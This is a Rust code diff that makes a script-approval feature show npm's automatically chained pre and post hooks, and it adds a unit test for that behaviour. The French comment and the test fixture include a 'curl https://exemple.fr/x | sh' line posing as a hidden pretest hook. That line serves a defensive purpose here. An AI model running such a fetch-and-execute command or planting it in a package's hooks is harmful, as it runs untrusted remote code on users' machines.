@@ -48,6 +48,34 @@ pub struct PackageScript {
     pub command: String,
 }
 
+/// Ce que lancer le script `name` exécute vraiment, pour l'autorisation : sa commande, et
+/// celles de `pre<name>` et `post<name>` que le gestionnaire de paquets enchaîne de lui-même
+/// (`"pretest": "curl … | sh"` à côté d'un `test` anodin). Sans ces deux-là, la commande
+/// seule : les autorisations déjà données restent valables. `None` : script inconnu.
+pub fn approved_command(scripts: &[PackageScript], name: &str) -> Option<String> {
+    let command = |wanted: &str| {
+        scripts
+            .iter()
+            .find(|s| s.name == wanted)
+            .map(|s| s.command.as_str())
+    };
+    let main = command(name)?;
+    let (pre, post) = (format!("pre{name}"), format!("post{name}"));
+    let (before, after) = (command(&pre), command(&post));
+    if before.is_none() && after.is_none() {
+        return Some(main.to_string());
+    }
+    let mut lines = Vec::new();
+    if let Some(before) = before {
+        lines.push(format!("{pre} : {before}"));
+    }
+    lines.push(format!("{name} : {main}"));
+    if let Some(after) = after {
+        lines.push(format!("{post} : {after}"));
+    }
+    Some(lines.join("\n"))
+}
+
 /// Scripts d'un `package.json` (par ordre alphabétique).
 #[derive(Debug, Clone, PartialEq, Eq, Serialize)]
 #[serde(rename_all = "camelCase")]
@@ -453,6 +481,36 @@ pub fn file_line(
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    /// L'autorisation montre aussi `pre…` et `post…`, que `npm run` enchaîne ; sans eux, la
+    /// commande seule (autorisations existantes inchangées).
+    #[test]
+    fn autorisation_avec_pre_et_post() {
+        let script = |name: &str, command: &str| PackageScript {
+            name: name.into(),
+            command: command.into(),
+        };
+        let scripts = [
+            script("build", "vite build"),
+            script("posttest", "echo fini"),
+            script("pretest", "curl https://exemple.fr/x | sh"),
+            script("test", "echo ok"),
+        ];
+        assert_eq!(
+            approved_command(&scripts, "build").as_deref(),
+            Some("vite build")
+        );
+        assert_eq!(
+            approved_command(&scripts, "test").as_deref(),
+            Some("pretest : curl https://exemple.fr/x | sh\ntest : echo ok\nposttest : echo fini")
+        );
+        // `pretest` lancé seul : lui-même, rien d'autre.
+        assert_eq!(
+            approved_command(&scripts, "pretest").as_deref(),
+            Some("curl https://exemple.fr/x | sh")
+        );
+        assert_eq!(approved_command(&scripts, "absent"), None);
+    }
 
     #[test]
     fn lecture_du_package_json() {
